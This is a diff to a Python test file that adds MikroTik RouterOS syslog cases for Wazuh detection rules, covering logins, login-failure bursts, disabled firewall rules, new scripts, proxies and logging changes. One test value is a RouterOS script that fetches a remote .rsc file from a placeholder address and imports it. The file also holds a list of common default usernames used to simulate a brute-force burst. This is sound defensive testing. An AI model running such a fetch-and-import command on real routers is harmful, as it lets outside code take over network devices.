@@ -2,11 +2,11 @@
 """Test cases for the 202000-202799 rules, the Endpoint Threats rules (203000-203399), the NemesIIS rules
 (204000-204099), the Windows Sigma rules (300001-300007), the MISP rules (100620-100622), the OpenCTI rules
 (100623-100625), the AbuseIPDB rule (100651), the Microsoft Defender for Endpoint rules (109000-109005, 109010-109016),
-the YARA rules (200100-200103), the Sysmon config reload rules (200070, 200640, 200641), the Sysmon Event 29 rules
-(109212, 128101-128114), the rules for Sysmon Events 6 and 17-25 (109203-109208, 116101-116106, 117101-117106,
-121101-121103, 121201), the Sysmon Event 7 exclusions (900123-900145, 900169-900186), the classic Windows PowerShell log
-rules (100534, 100550) and the rules that read a CDB list (100543, 102503, 200120, 200204), injected into a throwaway
-manager by run_tests.sh.
+the YARA rules (200100-200103), the MikroTik RouterOS rules (204100-204118), the Sysmon config reload rules (200070,
+200640, 200641), the Sysmon Event 29 rules (109212, 128101-128114), the rules for Sysmon Events 6 and 17-25
+(109203-109208, 116101-116106, 117101-117106, 121101-121103, 121201), the Sysmon Event 7 exclusions (900123-900145,
+900169-900186), the classic Windows PowerShell log rules (100534, 100550) and the rules that read a CDB list (100543,
+102503, 200120, 200204), injected into a throwaway manager by run_tests.sh.
 
 Every rule in these files has at least one case that must end on it, at its level; a case may also give the description
 the alert must have. Near misses must not end on the rule, and controls must stay on the stock or SOCFortress rule they
@@ -1923,6 +1923,152 @@ def yara():
     ]
 
 
+
+# RouterOS 7.25.3's own messages, captured from a Cloud Hosted Router, with documentation addresses. remoted passes a
+# syslog message on without its <PRI>, from the router's address: remote-log-format=syslog sends a BSD header, the
+# default format the topics and the message alone.
+MIKROTIK_ROUTER = "192.0.2.1"
+MIKROTIK_SSH = "ssh-cmd:admin@192.0.2.10"
+
+
+def mikrotik_event(message, header=True):
+    return {"kind": "text", "location": MIKROTIK_ROUTER,
+            "event": "Dec 17 04:02:23 core-rtr " + message if header else message}
+
+
+def mikrotik():
+    m = mikrotik_event
+    a = MIKROTIK_SSH
+    # A script longer than RouterOS's message: the first part has no closing bracket, the next part no shape at all
+    source = "/tool fetch url=http://203.0.113.80/u.rsc dst-path=u.rsc; /import u.rsc; "
+    long_add = 'new script added by %s (*7 = /system script add name=upd policy=read,write,test source="' % a
+    long_add += (source * 20)[:990 - len(long_add)]
+    assert ")" not in long_add[-60:], "the first part of a long message must end without its closing bracket"
+    rest = r'line true } }\r\;     \n  :local was false\r\;     \n}\r\;     \n")'
+    users = ["admin", "root", "support", "user", "test", "guest", "ubnt", "mikrotik"]
+    burst = []
+    for i, u in enumerate(users):
+        step = m("system,error,critical login failure for user %s from 203.0.113.45 via ssh" % u, header=False)
+        burst.append(("login failure %d of 8 from one address" % (i + 1), after(step) if i == 7 else step,
+                      "204104" if i == 7 else "204103", 10 if i == 7 else 5))
+    burst[-1] += ("MikroTik: repeated login failures from 203.0.113.45, possible break-in attempt",)
+    return [
+        ("SSH login (syslog format)", m("user admin logged in from 192.0.2.10 via ssh"), "204101", 3,
+         "MikroTik: admin logged in from 192.0.2.10 via ssh"),
+        ("Winbox login (default format: the topics first)",
+         m("system,info,account user netops logged in from 192.0.2.11 via winbox", header=False), "204101", 3,
+         "MikroTik: netops logged in from 192.0.2.11 via winbox"),
+        ("REST API logout", m("user admin logged out from 192.0.2.10 via rest-api"), "204102", 3,
+         "MikroTik: admin logged out from 192.0.2.10 via rest-api"),
+        ("the REST API's second login line, without an address, is left alone",
+         m("user admin logged in via api"), "not 2041", None),
+        ("a login failure (Wazuh's 2501 doesn't take it)", m("login failure for user admin from 203.0.113.44 via ssh"),
+         "204103", 5, "MikroTik: login failure for admin from 203.0.113.44 via ssh"),
+        ("a login failure on the REST API",
+         m("system,error,critical login failure for user nosuchuser from 203.0.113.46 via rest-api", header=False),
+         "204103", 5),
+    ] + burst + [
+        ("WireGuard peer connected (WGscript.rsc), a comment with a space",
+         m("wireguard user Bob Laptop logged in from 198.51.100.20"), "204105", 3,
+         "MikroTik: WireGuard peer Bob Laptop connected from 198.51.100.20"),
+        ("WireGuard peer disconnected",
+         m("script,info wireguard user peer3 logged out from 198.51.100.21", header=False), "204106", 3,
+         "MikroTik: WireGuard peer peer3 disconnected (last seen at 198.51.100.21)"),
+        ("PPTP user logged in", m("pptp,ppp,info,account vpnuser logged in, 10.88.0.2 from 198.51.100.22",
+                                  header=False), "204107", 3,
+         "MikroTik: VPN user vpnuser logged in from 198.51.100.22, given 10.88.0.2"),
+        ("PPTP user logged out", m("vpnuser logged out, 21 1050 458 17 14 from 198.51.100.22"), "204108", 3,
+         "MikroTik: VPN user vpnuser logged out after 21 seconds, from 198.51.100.22"),
+        ("a PPP status line is left alone", m("pptp,ppp,info <pptp-vpnuser>: authenticated", header=False),
+         "not 2041", None),
+        ("change made by a scheduled task (no user, no address)",
+         m("static dns entry added by scheduler:dns-sync (*3 = /ip dns static add address=192.168.88.23 name=sched.lan)"),
+         "204110", 3, "MikroTik: static dns entry added by scheduler:dns-sync"),
+        ("change made over the REST API (address ::)",
+         m("system,info address list entry added by api:admin@:: (*2 = /ip firewall address-list add "
+           "address=203.0.113.7 list=blocked)", header=False), "204110", 3,
+         "MikroTik: address list entry added by api:admin@::"),
+        ("change made in an SSH session, syslog format with the topics added",
+         m("system,info static dns entry added by ssh:admin@192.0.2.10 (*5 = /ip dns static add "
+           "address=192.168.88.40 name=int.lan)"), "204110", 3,
+         "MikroTik: static dns entry added by ssh:admin@192.0.2.10"),
+        ("a logging rule added on the console",
+         m("log rule added by console:admin+ct@serial0 (*9 = /system logging add action=remote topics=info)"),
+         "204110", 3),
+        ("router account added", m("user alice added by %s (*3 = /user add group=read name=alice)" % a), "204111",
+         12, "MikroTik: router account alice added by ssh-cmd:admin@192.0.2.10"),
+        ("router account's password changed (RouterOS logs no command)", m("user alice changed by %s/action:7 ()" % a),
+         "204112", 12, "MikroTik: router account change: user alice changed by ssh-cmd:admin@192.0.2.10/action:7"),
+        ("router account moved to the full group",
+         m("user alice changed by %s/action:8 (/user set alice group=full)" % a), "204112", 12),
+        ("router account removed",
+         m("system,info user alice removed by %s/action:10 (/user remove *3)" % a, header=False), "204112", 12),
+        ("a group's policies changed over the REST API",
+         m("user group ops changed by api:admin@::/action:30 (/user group set ops policy=read,write,test)"), "204112",
+         12, "MikroTik: router account change: user group ops changed by api:admin@::/action:30"),
+        ("a new group alone gives nobody anything",
+         m("user group ops added by %s (*4 = /user group add name=ops policy=read,test)" % a), "204110", 3),
+        ("VPN account added",
+         m("ppp secret <vpnuser> added by %s (*1 = /ppp secret add local-address=10.88.0.1 name=vpnuser "
+           "remote-address=10.88.0.2 service=l2tp)" % a), "204113", 10,
+         "MikroTik: VPN account vpnuser added by ssh-cmd:admin@192.0.2.10"),
+        ("VPN account's password changed", m("ppp secret <vpnuser> changed by %s/action:16 ()" % a), "204110", 3),
+        ("filter rule disabled", m("filter rule changed by %s/action:1 (/ip firewall filter set *1 disabled=yes)" % a),
+         "204114", 12,
+         "MikroTik: firewall protection taken away: filter rule changed by ssh-cmd:admin@192.0.2.10/action:1"),
+        ("filter rule disabled over the REST API",
+         m("system,info filter rule changed by api:admin@::/action:5 (/ip firewall filter set *2 disabled=yes)",
+           header=False), "204114", 12),
+        ("filter rule removed", m("filter rule removed by %s/action:24 (/ip firewall filter remove *3)" % a), "204114",
+         12),
+        ("raw rule removed", m("raw rule removed by %s/action:67 (/ip firewall raw remove *2)" % a), "204114", 12),
+        ("IPv6 filter rule removed", m("filter6 rule removed by %s/action:29 (/ipv6 firewall filter remove *1)" % a),
+         "204114", 12),
+        ("filter rule enabled again", m("filter rule changed by %s/action:2 (/ip firewall filter set *1 disabled=no)" % a),
+         "204115", 7, "MikroTik: firewall change: filter rule changed by ssh-cmd:admin@192.0.2.10/action:2"),
+        ("port forward added (NAT)",
+         m("nat rule added by %s (*1 = /ip firewall nat add action=dst-nat chain=dstnat dst-port=3389 protocol=tcp "
+           "to-addresses=192.168.88.10)" % a), "204115", 7),
+        ("mangle rule added",
+         m("mangle rule added by %s (*1 = /ip firewall mangle add action=passthrough chain=prerouting)" % a), "204115",
+         7),
+        ("script added",
+         m('new script added by %s (*1 = /system script add name=addx policy="" source="/ip dns static add name=x.lan '
+           'address=192.168.88.21")' % a), "204116", 10,
+         "MikroTik: script or scheduled task change: new script added by ssh-cmd:admin@192.0.2.10"),
+        ("scheduled task added",
+         m('new script scheduled by %s (*1 = /system scheduler add interval=1d name=upd on-event="/system script run '
+           'addx")' % a), "204116", 10),
+        ("script changed (RouterOS puts the verb first)",
+         m('changed script settings by %s/action:22 (/system script set addx policy="" source="/log info changed")' % a),
+         "204116", 10),
+        ("scheduled task changed",
+         m("changed scheduled script settings by %s/action:21 (/system scheduler set upd interval=2d)" % a), "204116",
+         10),
+        ("the first part of a long script, cut before its closing bracket", m(long_add), "204116", 10),
+        ("the part RouterOS sends after it is left alone", m(rest), "not 2041", None),
+        ("scheduled task removed",
+         m("script removed from scheduler by %s/action:31 (/system scheduler remove *1)" % a), "204110", 3),
+        ("SOCKS proxy turned on", m("socks config changed by %s (/ip socks set enabled=yes)" % a), "204117", 10,
+         "MikroTik: proxy change: socks config changed by ssh-cmd:admin@192.0.2.10"),
+        ("web proxy turned on", m("http proxy settings changed by %s (/ip proxy set enabled=yes port=8081)" % a),
+         "204117", 10),
+        ("SOCKS proxy turned off", m("socks config changed by %s (/ip socks set enabled=no)" % a), "204110", 3),
+        ("logging action changed (RouterOS logs no command)", m("log action changed by %s/action:26 ()" % a), "204118",
+         10, "MikroTik: logging change: log action changed by ssh-cmd:admin@192.0.2.10/action:26"),
+        ("logging rule removed", m("log rule removed by %s/action:74 (/system logging remove *D)" % a), "204118", 10),
+        ("near miss: a link coming up", m("interface,info ether1 link up", header=False), "not 2041", None),
+        ("near miss: another device's 'changed by' line",
+         {"kind": "text", "location": "192.0.2.2", "event": "Dec 17 04:02:23 web01 Password changed by root (uid=0)"},
+         "not 2041", None),
+        ("near miss: a logging prefix makes the message a program's, which the decoders leave alone",
+         m("rtr: user admin logged in from 192.0.2.10 via ssh"), "not 2041", None),
+        ("control: sshd's failed password stays on Wazuh's 5760",
+         {"kind": "text", "location": "/var/log/auth.log",
+          "event": "Dec 17 04:02:23 web01 sshd[2211]: Failed password for root from 203.0.113.9 port 51515 ssh2"},
+         "5760", 5),
+    ]
+
 def phases():
     aws_main, aws_burst, aws_sweep, aws_dryrun = aws()
     gh_main, gh_clones = github()
@@ -1959,6 +2105,7 @@ def phases():
         ("sysmon_config_reload", sysmon_config_reload()),
         ("office_defender", office_defender()),
         ("yara", yara()),
+        ("mikrotik", mikrotik()),
     ]
 
 
@@ -2012,7 +2159,7 @@ RULE_FILES = ["Windows_Sysmon/202000-sysmon_lsass_dump_injection.xml", "Active D
               "Microsoft IIS/204000-iis_nemesiis.xml", "Windows Sigma Rules/300001-win_sigma_rules_builtin.xml",
               "OpenCTI/100623-opencti.xml", "AbuseIPDB/100651-abuseipdb.xml",
               "Office Defender/109000-microsoft_defender.xml", "Windows_Sysmon/200070-sysmon_reload.xml",
-              "Yara/200100-yara_rules.xml",
+              "Yara/200100-yara_rules.xml", "Mikrotik/204100-mikrotik_routeros.xml",
               "Windows_Sysmon/116101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT17.xml",
               "Windows_Sysmon/117101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT18.xml",
               "Windows_Sysmon/121101-MITRE_TECHNIQUES_FROM_SYSMON_EVENT22.xml",
@@ -2050,7 +2197,7 @@ def verdict(want, level, r, description=None):
 
 
 def main():
-    ap = argparse.ArgumentParser(description="202000-204099, 300001-300007, MISP, OpenCTI, AbuseIPDB, Defender for "
+    ap = argparse.ArgumentParser(description="202000-204118, 300001-300007, MISP, OpenCTI, AbuseIPDB, Defender for "
                                  "Endpoint, YARA, Sysmon Event 29 and 7, Sysmon config reload, PowerShell and CDB list "
                                  "rule tests (run by run_tests.sh)")
     ap.add_argument("--container")
